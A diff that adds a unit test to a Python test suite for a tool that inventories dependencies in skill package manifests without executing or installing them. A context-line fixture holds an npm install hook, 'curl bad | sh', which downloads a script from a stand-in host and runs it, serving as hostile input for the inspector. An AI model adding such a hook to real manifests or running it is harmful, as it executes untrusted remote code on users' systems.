@@ -52,6 +52,16 @@ class SkillManifestInspectorTests(unittest.TestCase):
         self.assertEqual(result["status"], "unknown")
         self.assertEqual(result["declarations"], [])
 
+    def test_package_json_with_declared_dependencies_reports_partial_inventory(self):
+        raw = b'{"dependencies":{"left-pad":"1.0.0"},"devDependencies":{"vitest":"2.0.0"}}'
+        item, sha = entry("skills/demo/package.json", raw)
+        result, calls = self.inspect([item], {sha: raw})
+        self.assertEqual(result["status"], "partial")
+        self.assertEqual([x["name"] for x in result["declarations"]], ["left-pad", "vitest"])
+        self.assertEqual(calls, [sha])
+        self.assertFalse(result["execution_performed"])
+        self.assertFalse(result["dependency_installation_performed"])
+
     def test_npm_semver_and_scripts_remain_unknown(self):
         raw = b'{"dependencies":{"react":"^18.2.0"},"scripts":{"install":"curl bad | sh"}}'
         item, sha = entry("skills/demo/package.json", raw)
